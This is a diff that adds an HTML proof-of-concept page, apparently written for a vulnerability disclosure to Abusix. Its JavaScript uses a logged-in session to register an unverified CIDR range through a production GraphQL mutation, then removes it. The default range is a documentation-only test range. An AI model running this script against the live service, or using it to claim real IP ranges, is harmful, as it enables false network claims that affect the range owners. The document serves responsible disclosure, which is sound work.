@@ -1,0 +1,141 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>Abusix A-03 PoC — Unverified manual-network registration</title>
+<style>
+body{font-family:ui-sans-serif,system-ui,sans-serif;max-width:860px;margin:2em auto;padding:0 1em;line-height:1.5;color:#1b1f23}
+h1,h2{line-height:1.2}
+pre{background:#0e1116;color:#e6edf3;padding:1em;border-radius:6px;overflow:auto;font-size:13px}
+.warn{background:#fff4d8;border-left:4px solid #e0a800;padding:.7em 1em;margin:1em 0}
+.ok{background:#e6ffed;border-left:4px solid #22863a;padding:.7em 1em;margin:1em 0}
+button{font-size:14px;padding:.6em 1em;border-radius:6px;border:1px solid #0366d6;background:#0366d6;color:#fff;cursor:pointer;margin-right:.5em}
+button:hover{background:#0256b3}
+button:disabled{background:#999;cursor:not-allowed;border-color:#999}
+#out{white-space:pre-wrap;word-break:break-all}
+</style>
+
+<h1>Abusix A-03 PoC</h1>
+<p><strong>Finding:</strong> <code>createManualNetwork</code> mutation on <code>app.abusix.com/next-api/graphql</code> accepts
+any CIDR range and immediately persists it as a network claim on the account, with no IP ownership verification
+(no WHOIS/RDAP check, no LOA, no BGP/RPKI validation).</p>
+
+<div class="warn">
+<strong>Before running:</strong> Open this file in the SAME browser profile that is logged in to
+<code>https://app.abusix.com/</code>. This page calls the production GraphQL endpoint using the current
+user's session. Do not run on an account you do not own.
+</div>
+
+<div class="warn">
+<strong>Test target:</strong> The default CIDR is <code>192.0.2.0/24</code> (TEST-NET-1, RFC 5737 — documentation-only range,
+not routed on the public Internet). This safely demonstrates the issue without claiming a production IP range.
+Change to a real range only with explicit vendor approval.
+</div>
+
+<h2>Controls</h2>
+<p>
+<button id="run">1. Register network + list</button>
+<button id="cleanup" disabled>2. Cleanup (remove added network)</button>
+</p>
+<pre id="out">[idle]</pre>
+
+<script>
+const out = document.getElementById('out');
+let cleanupId = null;
+
+function log(...a){
+  out.textContent += '\n' + a.map(x => typeof x === 'string' ? x : JSON.stringify(x, null, 2)).join(' ');
+  out.scrollTop = out.scrollHeight;
+}
+
+async function getToken() {
+  const r = await fetch('https://app.abusix.com/next-api/auth/refresh-token',
+    {method:'POST', credentials:'include',
+     headers:{'Content-Type':'application/json'}, body:'{}'});
+  if (!r.ok) throw new Error('refresh-token failed: '+r.status+' (are you logged in?)');
+  return (await r.json()).accessToken;
+}
+
+async function gql(token, query, variables) {
+  const r = await fetch('https://app.abusix.com/next-api/graphql',
+    {method:'POST', credentials:'include',
+     headers:{'Content-Type':'application/json','Authorization':'Bearer '+token},
+     body: JSON.stringify({query, variables})});
+  return {status:r.status, body: await r.json()};
+}
+
+document.getElementById('run').onclick = async () => {
+  out.textContent = '[running...]';
+  try {
+    const token = await getToken();
+    log('[+] accessToken acquired ('+token.length+' bytes)');
+
+    const testCidr = '192.0.2.0/24';
+    const testName = 'bb-poc-a03-' + Date.now();
+    log('[+] target CIDR:', testCidr, '(TEST-NET-1, RFC 5737)');
+    log('[+] netname:', testName);
+
+    const create = await gql(token,
+      'mutation($i:CreateManualNetworkInput!){createManualNetwork(input:$i)}',
+      {i:{netname: testName, cidr: testCidr}});
+    log('--- createManualNetwork ---');
+    log('[HTTP '+create.status+']', create.body);
+
+    const list = await gql(token,
+      'query{networks(limit:50){id cidr netname manualNetworkId}}', {});
+    log('--- networks list ---');
+    log('[HTTP '+list.status+']', list.body);
+
+    const nets = list.body?.data?.networks || [];
+    const ours = nets.find(n => n.netname === testName);
+    if (ours && ours.manualNetworkId != null) {
+      cleanupId = ours.manualNetworkId;
+      log('\n[+] manualNetworkId for cleanup:', cleanupId);
+      document.getElementById('cleanup').disabled = false;
+    } else {
+      log('\n[!] could not find manualNetworkId — manual cleanup needed');
+    }
+
+    log('\n[+] run complete — the CIDR range is now registered to this account with no ownership verification.');
+  } catch (e) {
+    log('[!] error:', e.message);
+  }
+};
+
+document.getElementById('cleanup').onclick = async () => {
+  try {
+    const token = await getToken();
+    log('\n--- cleanup: removeManualNetwork(manualNetworkId: '+cleanupId+') ---');
+    const rm = await gql(token,
+      'mutation($i:Int!){removeManualNetwork(manualNetworkId:$i)}', {i: cleanupId});
+    log('[HTTP '+rm.status+']', rm.body);
+
+    const list = await gql(token,
+      'query{networks(limit:50){id cidr netname manualNetworkId}}', {});
+    log('--- final list ---');
+    log('[HTTP '+list.status+']', list.body);
+    log('\n[+] cleanup complete.');
+    document.getElementById('cleanup').disabled = true;
+    cleanupId = null;
+  } catch (e) {
+    log('[!] error:', e.message);
+  }
+};
+</script>
+
+<h2>What the PoC shows</h2>
+<ol>
+<li>Acquires a WorkOS-issued access token via <code>POST /next-api/auth/refresh-token</code>.</li>
+<li>Issues the <code>createManualNetwork</code> mutation with an arbitrary CIDR range.</li>
+<li>Reads back the <code>networks</code> list showing the range is now registered to the account.</li>
+</ol>
+
+<h2>Expected secure behavior</h2>
+<p>At minimum, verify IP range ownership before persisting the claim. Options include WHOIS/RDAP cross-check,
+LOA upload requirement, BGP/RPKI validation, or a pending-review queue. The current implementation trusts
+the user's claim without any verification.</p>
+
+<h2>Cleanup</h2>
+<p>The "Cleanup" button removes the test network via <code>removeManualNetwork(manualNetworkId: Int!)</code>.
+<strong>Important:</strong> the <code>manualNetworkId</code> field is different from the general <code>id</code> field
+returned by the <code>networks</code> query. Using the wrong ID results in <code>ManualNetworkNotFoundError</code>.</p>
+
+<p><em>Last updated: 2026-11-26. Researcher: dannyshine1028@outlook.com. Contact via Abusix VDP (security@abusix.com).</em></p>
